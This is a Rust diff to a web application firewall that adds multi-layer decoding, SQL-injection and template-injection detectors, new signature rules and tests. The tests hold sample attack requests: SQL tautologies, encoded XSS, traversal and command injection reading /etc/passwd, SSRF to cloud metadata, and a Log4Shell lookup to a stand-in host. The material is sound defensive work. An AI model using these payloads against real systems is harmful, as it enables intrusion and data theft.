@@ -326,11 +326,152 @@ fn url_decode_once(input: &[u8]) -> (Vec<u8>, bool) {
     (out, changed)
 }
 
+fn decode_html_entities_once(s: &str) -> (String, bool) {
+    if !s.contains('&') {
+        return (s.to_string(), false);
+    }
+    let bytes = s.as_bytes();
+    let mut out = String::with_capacity(s.len());
+    let mut changed = false;
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'&' {
+            let rest = &s[i + 1..];
+            // Numeric entity: &#NN; or &#xHH; (semicolon optional in HTML5)
+            if let Some(after_hash) = rest.strip_prefix('#') {
+                let (is_hex, digits_src, prefix_len) =
+                    if let Some(h) = after_hash.strip_prefix('x').or_else(|| after_hash.strip_prefix('X')) {
+                        (true, h, 3usize)
+                    } else {
+                        (false, after_hash, 2usize)
+                    };
+                let mut dlen = 0usize;
+                for b in digits_src.bytes() {
+                    let ok = if is_hex {
+                        b.is_ascii_hexdigit()
+                    } else {
+                        b.is_ascii_digit()
+                    };
+                    if ok && dlen < 8 {
+                        dlen += 1;
+                    } else {
+                        break;
+                    }
+                }
+                if dlen > 0 {
+                    let num_str = &digits_src[..dlen];
+                    let radix = if is_hex { 16 } else { 10 };
+                    if let Ok(code) = u32::from_str_radix(num_str, radix) {
+                        if let Some(ch) = char::from_u32(code) {
+                            let has_semi = digits_src.as_bytes().get(dlen) == Some(&b';');
+                            out.push(ch);
+                            i += prefix_len + dlen + usize::from(has_semi);
+                            changed = true;
+                            continue;
+                        }
+                    }
+                }
+            } else {
+                // Common named HTML entities (already ASCII-lowercased by caller)
+                const NAMED: &[(&str, char)] = &[
+                    ("lt;", '<'),
+                    ("gt;", '>'),
+                    ("quot;", '"'),
+                    ("apos;", '\''),
+                    ("amp;", '&'),
+                    ("sol;", '/'),
+                    ("bsol;", '\\'),
+                    ("lbrace;", '{'),
+                    ("rbrace;", '}'),
+                    ("lcub;", '{'),
+                    ("rcub;", '}'),
+                    ("dollar;", '$'),
+                    ("num;", '#'),
+                    ("percnt;", '%'),
+                    ("colon;", ':'),
+                    ("semi;", ';'),
+                    ("equals;", '='),
+                    ("lpar;", '('),
+                    ("rpar;", ')'),
+                    ("tab;", ' '),
+                    ("newline;", ' '),
+                ];
+                let mut matched = false;
+                for &(ent, ch) in NAMED {
+                    if rest.starts_with(ent) {
+                        out.push(ch);
+                        i += 1 + ent.len();
+                        changed = true;
+                        matched = true;
+                        break;
+                    }
+                }
+                if matched {
+                    continue;
+                }
+            }
+        }
+        let ch = s[i..].chars().next().unwrap();
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    (out, changed)
+}
+
+fn decode_backslash_escapes_once(s: &str) -> (String, bool) {
+    if !s.contains('\\') {
+        return (s.to_string(), false);
+    }
+    let bytes = s.as_bytes();
+    let mut out = String::with_capacity(s.len());
+    let mut changed = false;
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'\\' && i + 1 < bytes.len() {
+            let next = bytes[i + 1];
+            if (next == b'x' || next == b'X') && i + 3 < bytes.len() {
+                if let (Some(h), Some(l)) = (hex_val(bytes[i + 2]), hex_val(bytes[i + 3])) {
+                    let v = (h << 4) | l;
+                    out.push(v as char);
+                    i += 4;
+                    changed = true;
+                    continue;
+                }
+            } else if (next == b'u' || next == b'U') && i + 5 < bytes.len() {
+                if let (Some(a), Some(b), Some(c), Some(d)) = (
+                    hex_val(bytes[i + 2]),
+                    hex_val(bytes[i + 3]),
+                    hex_val(bytes[i + 4]),
+                    hex_val(bytes[i + 5]),
+                ) {
+                    let code = ((a as u32) << 12) | ((b as u32) << 8) | ((c as u32) << 4) | (d as u32);
+                    if let Some(ch) = char::from_u32(code) {
+                        out.push(ch);
+                        i += 6;
+                        changed = true;
+                        continue;
+                    }
+                }
+            }
+        }
+        let ch = s[i..].chars().next().unwrap();
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    (out, changed)
+}
+
 fn collapse_spaces(s: &str) -> String {
     let mut collapsed = String::with_capacity(s.len());
     let mut prev_space = false;
     for ch in s.chars() {
-        let is_sp = ch == ' ' || ch == '\t' || ch == '\r' || ch == '\n';
+        let is_sp = ch == ' '
+            || ch == '\t'
+            || ch == '\r'
+            || ch == '\n'
+            || ch == '\x0b'
+            || ch == '\x0c'
+            || ch == '\u{00a0}';
         if is_sp {
             if !prev_space {
                 collapsed.push(' ');
@@ -355,44 +496,166 @@ fn strip_sql_comments(mut s: String, replacement: &str) -> String {
     collapse_spaces(&s)
 }
 
-/// Multi-pass canonicalization (up to 3 rounds URL decoding + HTML entities +
-/// SQL comment normalization + AVX2 ASCII lowercase).
-/// Returns `(comment_elided_form, comment_spaced_form, saw_null)` so BOTH
-/// `UN/**/ION SEL/**/ECT` and `1/**/UNION/**/SELECT` evasions are caught.
-pub fn canonicalize_for_waf(raw: &[u8]) -> (String, String, bool) {
+/// Fixpoint multi-layer canonicalization (URL decoding + full named/numeric HTML
+/// entity decoding + `\xHH`/`\uHHHH` escape decoding up to 10 passes + SQL comment
+/// normalization + AVX2 ASCII lowercase).
+/// Returns `(comment_elided_form, comment_spaced_form, saw_null, decode_rounds)`.
+pub fn canonicalize_for_waf_detailed(raw: &[u8]) -> (String, String, bool, u8) {
     let mut buf = raw.to_vec();
     let mut saw_null = buf.contains(&0);
-    for _ in 0..3 {
-        let (next, changed) = url_decode_once(&buf);
-        if next.contains(&0) {
+    let mut decode_rounds: u8 = 0;
+
+    // Decode interleaved URL / HTML-entity / backslash-hex encodings to fixpoint (cap 10 rounds)
+    for _ in 0..10 {
+        let mut round_changed = false;
+
+        let (url_next, url_ch) = url_decode_once(&buf);
+        if url_next.contains(&0) {
             saw_null = true;
         }
-        buf = next;
-        if !changed {
+        buf = url_next;
+        round_changed |= url_ch;
+
+        ascii_tolower(&mut buf);
+        let mut text = String::from_utf8_lossy(&buf).into_owned();
+
+        let (ent_next, ent_ch) = decode_html_entities_once(&text);
+        if ent_ch {
+            if ent_next.as_bytes().contains(&0) {
+                saw_null = true;
+            }
+            text = ent_next;
+            round_changed = true;
+        }
+
+        let (esc_next, esc_ch) = decode_backslash_escapes_once(&text);
+        if esc_ch {
+            if esc_next.as_bytes().contains(&0) {
+                saw_null = true;
+            }
+            text = esc_next;
+            round_changed = true;
+        }
+
+        buf = text.into_bytes();
+        if round_changed {
+            decode_rounds = decode_rounds.saturating_add(1);
+        } else {
             break;
         }
     }
+
     ascii_tolower(&mut buf);
-    let mut s = String::from_utf8_lossy(&buf).into_owned();
-    // Common HTML entity obfuscations
-    if s.contains('&') {
-        s = s
-            .replace("&lt;", "<")
-            .replace("&gt;", ">")
-            .replace("&quot;", "\"")
-            .replace("&#39;", "'")
-            .replace("&#x27;", "'")
-            .replace("&#60;", "<")
-            .replace("&#x3c;", "<");
-    }
+    let s = String::from_utf8_lossy(&buf).into_owned();
     if s.contains("/*") {
         let elided = strip_sql_comments(s.clone(), "");
         let spaced = strip_sql_comments(s, " ");
-        (elided, spaced, saw_null)
+        (elided, spaced, saw_null, decode_rounds)
     } else {
         let c = collapse_spaces(&s);
-        (c, String::new(), saw_null)
+        (c, String::new(), saw_null, decode_rounds)
     }
+}
+
+/// Backwards-compatible wrapper returning `(comment_elided_form, comment_spaced_form, saw_null)`.
+pub fn canonicalize_for_waf(raw: &[u8]) -> (String, String, bool) {
+    let (a, b, saw_null, _) = canonicalize_for_waf_detailed(raw);
+    (a, b, saw_null)
+}
+
+/// Structural SQLi tautology detector catching `'='1`, `'a'='a'`, `'1'='1'`,
+/// `'or'1'='1`, `1' or 2=2`, `or true--`, `admin'--`, `') or (1=1)`, etc.
+/// without false-positiving on benign English text or JSON payloads.
+fn detect_sqli_tautology(s: &str) -> Option<&'static str> {
+    let b = s.as_bytes();
+    // 1) Quote-equals tautology: `'='` (e.g. `'='1`, `'a'='a'`, `''=''`) or `'='` with optional spaces
+    if s.contains("'='") || s.contains("' = '") || s.contains("''=''") || s.contains("'!='") {
+        return Some("quote-equals tautology");
+    }
+    // 2) Quoted SQL comment termination: `'--`, `' --`, `'#`, `')--`, `')#`
+    if s.contains("'--") || s.contains("' --") || s.contains("')--") || s.contains("') --") {
+        return Some("quote-comment termination");
+    }
+    // 3) Quote + OR/AND boolean injection (with or without spaces / parens)
+    if s.contains("'or'")
+        || s.contains("' or '")
+        || s.contains("'or(")
+        || s.contains("' or(")
+        || s.contains("')or(")
+        || s.contains("') or (")
+        || s.contains("') or '")
+        || s.contains("'||'")
+        || s.contains("' or true")
+        || s.contains("'or true")
+        || s.contains(" or true--")
+        || s.contains(" or true ")
+    {
+        return Some("boolean quote injection");
+    }
+    // 4) Generic `or <tok>=<tok>` / `or(<tok>=<tok>)` numeric or short-token tautology (e.g., `or 2=2`, `' or 42=42`)
+    for (idx, _) in s.match_indices("or") {
+        let prev_ok = idx == 0
+            || matches!(b[idx - 1], b' ' | b'\'' | b'"' | b')' | b';' | b'(');
+        let after = idx + 2;
+        if !prev_ok || after >= b.len() {
+            continue;
+        }
+        if !matches!(b[after], b' ' | b'(' | b'\'' | b'"') {
+            continue;
+        }
+        let tail = s[after..].trim_start_matches([' ', '(']);
+        if let Some(eq_pos) = tail.find('=') {
+            if eq_pos > 0 && eq_pos <= 16 {
+                let lhs = tail[..eq_pos].trim().trim_matches(['\'', '"']);
+                let rhs_full = tail[eq_pos + 1..].trim_start();
+                let rhs_tok: String = rhs_full
+                    .chars()
+                    .take_while(|c| c.is_ascii_alphanumeric() || *c == '\'' || *c == '"')
+                    .collect();
+                let rhs = rhs_tok.trim_matches(['\'', '"']);
+                if !lhs.is_empty()
+                    && lhs == rhs
+                    && lhs.bytes().all(|c| c.is_ascii_alphanumeric())
+                {
+                    return Some("boolean equality tautology");
+                }
+            }
+        }
+    }
+    None
+}
+
+/// Structural EL/SSTI expression detector catching `${7*7}`, `${T(java...)}`,
+/// `${ctx.*}`, `#{7*7}`, `*{7*7}` while avoiding false positives on harmless currency (`$50`).
+fn detect_el_ssti(s: &str) -> Option<&'static str> {
+    let mut start = 0usize;
+    while let Some(rel) = s[start..].find("${") {
+        let open = start + rel + 2;
+        if let Some(close_rel) = s[open..].find('}') {
+            let expr = s[open..open + close_rel].trim();
+            if !expr.is_empty() && expr.len() <= 256 {
+                let has_math_or_call = expr.contains('*')
+                    || expr.contains('/')
+                    || expr.contains('+')
+                    || expr.contains('(')
+                    || expr.contains("t(")
+                    || expr.contains(':')
+                    || expr.contains("runtime")
+                    || expr.contains("class")
+                    || expr.contains("env")
+                    || expr.contains("sys")
+                    || expr.contains("self.")
+                    || expr.contains("config");
+                if has_math_or_call {
+                    return Some("EL/SSTI ${...} expression");
+                }
+            }
+            start = open + close_rel + 1;
+        } else {
+            break;
+        }
+    }
+    None
 }
 
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
@@ -459,6 +722,12 @@ const OWASP_RULES: &[SignatureRule] = &[
     SignatureRule { id: "AEGIS-SQLI-010", category: WafCategory::SqlInjection, score: 55, pattern: "waitfor delay" },
     SignatureRule { id: "AEGIS-SQLI-011", category: WafCategory::SqlInjection, score: 60, pattern: "xp_cmdshell" },
     SignatureRule { id: "AEGIS-SQLI-012", category: WafCategory::SqlInjection, score: 55, pattern: "';--" },
+    SignatureRule { id: "AEGIS-SQLI-013", category: WafCategory::SqlInjection, score: 55, pattern: "pg_sleep(" },
+    SignatureRule { id: "AEGIS-SQLI-014", category: WafCategory::SqlInjection, score: 55, pattern: "extractvalue(" },
+    SignatureRule { id: "AEGIS-SQLI-015", category: WafCategory::SqlInjection, score: 55, pattern: "updatexml(" },
+    SignatureRule { id: "AEGIS-SQLI-016", category: WafCategory::SqlInjection, score: 60, pattern: "into outfile" },
+    SignatureRule { id: "AEGIS-SQLI-017", category: WafCategory::SqlInjection, score: 60, pattern: "load_file(" },
+    SignatureRule { id: "AEGIS-SQLI-018", category: WafCategory::SqlInjection, score: 55, pattern: "union(select" },
     // Cross-Site Scripting (XSS)
     SignatureRule { id: "AEGIS-XSS-001", category: WafCategory::CrossSiteScripting, score: 65, pattern: "<script" },
     SignatureRule { id: "AEGIS-XSS-002", category: WafCategory::CrossSiteScripting, score: 60, pattern: "javascript:" },
@@ -498,6 +767,13 @@ const OWASP_RULES: &[SignatureRule] = &[
     SignatureRule { id: "AEGIS-JNDI-003", category: WafCategory::Log4ShellSsti, score: 70, pattern: "${lower:" },
     SignatureRule { id: "AEGIS-SSTI-001", category: WafCategory::Log4ShellSsti, score: 60, pattern: "{{" },
     SignatureRule { id: "AEGIS-SSTI-002", category: WafCategory::Log4ShellSsti, score: 55, pattern: "{%" },
+    SignatureRule { id: "AEGIS-SSTI-003", category: WafCategory::Log4ShellSsti, score: 60, pattern: "#{" },
+    SignatureRule { id: "AEGIS-SSTI-004", category: WafCategory::Log4ShellSsti, score: 60, pattern: "<%=" },
+    SignatureRule { id: "AEGIS-SSTI-005", category: WafCategory::Log4ShellSsti, score: 55, pattern: "*{" },
+    SignatureRule { id: "AEGIS-SSTI-006", category: WafCategory::Log4ShellSsti, score: 70, pattern: "__class__" },
+    SignatureRule { id: "AEGIS-SSTI-007", category: WafCategory::Log4ShellSsti, score: 70, pattern: "__subclasses__" },
+    SignatureRule { id: "AEGIS-SSTI-008", category: WafCategory::Log4ShellSsti, score: 70, pattern: "__globals__" },
+    SignatureRule { id: "AEGIS-SSTI-009", category: WafCategory::Log4ShellSsti, score: 70, pattern: "__builtins__" },
 ];
 
 // =========================================================================
@@ -764,6 +1040,8 @@ impl WafEngine {
         let mut needs_deep_scan = waf_first_trigger(req.raw_target.as_bytes()).is_some()
             || (!req.body.is_empty() && waf_first_trigger(&req.body).is_some())
             || req.raw_target.contains("..")
+            || req.raw_target.contains("&#")
+            || req.raw_target.contains("__")
             || req.raw_target.contains("169.254.169.254")
             || !req.query.is_empty()
             || !req.body.is_empty();
@@ -800,7 +1078,7 @@ impl WafEngine {
             if raw.is_empty() {
                 return;
             }
-            let (canon1, canon2, saw_null) = canonicalize_for_waf(raw);
+            let (canon1, canon2, saw_null, decode_rounds) = canonicalize_for_waf_detailed(raw);
             if saw_null {
                 total_score += 75;
                 matches.push(WafMatch {
@@ -808,6 +1086,23 @@ impl WafEngine {
                     category: WafCategory::PathTraversal,
                     score: 75,
                     detail: format!("null byte injection in {label}"),
+                });
+            }
+            if decode_rounds >= 4 && !matches.iter().any(|m| m.rule_id == "AEGIS-OBF-001") {
+                total_score += 55;
+                matches.push(WafMatch {
+                    rule_id: "AEGIS-OBF-001".to_string(),
+                    category: WafCategory::ProtocolSmuggling,
+                    score: 55,
+                    detail: format!("excessive multi-layer encoding ({decode_rounds} rounds) in {label}"),
+                });
+            } else if decode_rounds >= 3 && !matches.iter().any(|m| m.rule_id == "AEGIS-OBF-002") {
+                total_score += 25;
+                matches.push(WafMatch {
+                    rule_id: "AEGIS-OBF-002".to_string(),
+                    category: WafCategory::ProtocolSmuggling,
+                    score: 25,
+                    detail: format!("triple-layer encoding ({decode_rounds} rounds) in {label}"),
                 });
             }
             for rule in OWASP_RULES {
@@ -822,6 +1117,32 @@ impl WafEngine {
                             detail: format!("matched '{}' in {label}", rule.pattern),
                         });
                     }
+                }
+            }
+            if !matches.iter().any(|m| m.rule_id == "AEGIS-SQLI-TAUT") {
+                if let Some(reason) = detect_sqli_tautology(&canon1)
+                    .or_else(|| (!canon2.is_empty()).then(|| detect_sqli_tautology(&canon2)).flatten())
+                {
+                    total_score += 55;
+                    matches.push(WafMatch {
+                        rule_id: "AEGIS-SQLI-TAUT".to_string(),
+                        category: WafCategory::SqlInjection,
+                        score: 55,
+                        detail: format!("{reason} in {label}"),
+                    });
+                }
+            }
+            if !matches.iter().any(|m| m.rule_id == "AEGIS-SSTI-EL") {
+                if let Some(reason) = detect_el_ssti(&canon1)
+                    .or_else(|| (!canon2.is_empty()).then(|| detect_el_ssti(&canon2)).flatten())
+                {
+                    total_score += 60;
+                    matches.push(WafMatch {
+                        rule_id: "AEGIS-SSTI-EL".to_string(),
+                        category: WafCategory::Log4ShellSsti,
+                        score: 60,
+                        detail: format!("{reason} in {label}"),
+                    });
                 }
             }
         };
@@ -919,12 +1240,25 @@ mod tests {
         let attacks: &[(&str, &[u8])] = &[
             ("sqli-comment-inline", b"GET /users?id=1%20UN/**/ION%20SEL/**/ECT%20password%20FROM%20users HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
             ("sqli-comment-space", b"GET /users?id=1/**/UNION/**/SELECT/**/password HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("sqli-tautology-quote-eq", b"GET /login?u='%3D'1 HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("sqli-tautology-or-str", b"GET /login?u=1'%20OR%20'a'='a HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("sqli-tautology-spaceless", b"GET /login?u=1'or'1'='1 HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("sqli-tautology-num", b"GET /login?u=1%20or%202=2 HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("sqli-quote-comment", b"GET /login?u=admin'-- HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
             ("xss-html-ent", b"GET /search?q=%26lt%3Bscript%26gt%3Balert(1)%26lt%3B/script%26gt%3B HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("xss-padded-num-ent", b"GET /search?q=%26%230000060%3Bscript%26%2362%3B HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("xss-ent-over-url", b"GET /search?q=%26%23x25%3B3cscript HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
             ("double-enc-lfi", b"GET /static/%252e%252e/%252e%252e/etc/passwd HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("triple-enc-lfi", b"GET /static/%25252e%25252e%25252fetc%25252fpasswd HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("quad-enc-lfi", b"GET /static/%2525252e%2525252e%2525252fetc%2525252fpasswd HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
             ("cmdi", b"GET /ping?host=127.0.0.1%3B%20cat%20/etc/passwd HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
             ("ssrf-aws", b"GET /fetch?url=http://169.254.169.254/latest/meta-data/ HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
             ("log4shell-ua", b"GET / HTTP/1.1\r\nHost: aegis.local\r\nUser-Agent: ${jndi:ldap://evil.test/a}\r\n\r\n"),
-            ("ssti", b"POST /render HTTP/1.1\r\nHost: aegis.local\r\nContent-Length: 11\r\n\r\n{{7*7}}test"),
+            ("ssti-jinja", b"POST /render HTTP/1.1\r\nHost: aegis.local\r\nContent-Length: 11\r\n\r\n{{7*7}}test"),
+            ("ssti-el-math", b"GET /render?q=${7*7} HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("ssti-ruby-hash", b"GET /render?q=%23%7B7*7%7D HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("ssti-erb", b"GET /render?q=%3C%25%3D7*7%25%3E HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
+            ("ssti-python-dunder", b"GET /render?q=__class__ HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
             ("null-byte", b"GET /img.png%00.php HTTP/1.1\r\nHost: aegis.local\r\n\r\n"),
         ];
 
